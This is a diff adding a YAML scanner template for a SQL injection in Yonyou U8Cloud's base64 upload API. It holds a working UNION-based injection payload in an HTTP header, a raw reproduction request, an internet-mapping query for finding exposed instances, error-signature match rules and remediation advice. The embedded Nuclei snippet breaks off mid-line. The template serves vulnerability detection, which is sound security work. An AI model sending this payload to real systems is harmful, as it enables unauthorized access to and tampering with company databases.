@@ -1,0 +1,112 @@
+Id:
+VulnIde: 'vuln-Tss-0499-2'
+Name: '用友-U8C-SQL注入-base64'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/u8cloud/api/file/upload/base64'
+    Headers: |-
+      Content-Type: application/json
+      isEncrypt: N
+      sign: token
+      system: 1' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,CHAR(113)+CHAR(106)+CHAR(120)+CHAR(112)+CHAR(113)+ISNULL(CAST(111*111 AS VARCHAR(4000)),CHAR(32))+CHAR(113)+CHAR(120)+CHAR(113)+CHAR(120)+CHAR(113),NULL-- QIwq
+      trantype: pk
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】免责声明
+
+  此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！
+
+  0x01 产品简介
+
+  用友U8Cloud是用友网络科技股份有限公司（简称“用友网络”）推出的一款云端企业管理软件。用友U8Cloud提供了全面的企业管理功能，包括财务管理、人力资源管理、供应链管理、采购管理、销售管理等。支持多种业务模式，适用于不同行业和企业规模的需求，帮助企业实现数字化转型和云端化管理。
+
+
+
+
+
+  
+
+  0x02 漏洞概述
+
+  用友U8Cloud base64 接口存在SQL注入漏洞，该漏洞使得攻击者可以通过构造精心设计的恶意SQL语句，成功执行未经授权的数据库操作。此漏洞可能导致敏感信息泄露、数据库被篡改或其他安全风险。
+
+  0x03 网络测绘
+
+
+  app="用友-U8-Cloud" || body="/api/uclient/public/"
+
+  0x04 漏洞复现
+
+
+
+
+
+  
+
+
+  POST /u8cloud/api/file/upload/base64 HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.60 Safari/537.36 Edg/100.0.1185.29
+  Content-Length: 0
+  Connection: close
+  Content-Type: application/json
+  isEncrypt: N
+  sign: token
+  system: 1' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,CHAR(113)+CHAR(106)+CHAR(120)+CHAR(112)+CHAR(113)+ISNULL(CAST(111*111 AS VARCHAR(4000)),CHAR(32))+CHAR(113)+CHAR(120)+CHAR(113)+CHAR(120)+CHAR(113),NULL-- QIwq
+  trantype: pk
+  Accept-Encoding: gzip
+
+  0x05 Nuclei
+
+
+  id: yonyou-u8cloud-base64-sqli
+
+  info:
+  name: yonyou-u8cloud-base64-sqli
+  author: rain
+  severity: Critical
+  metadata: 
+  fofa-query: app="用友-U8-Cloud" || body="/api/uclient/p
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-6692）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
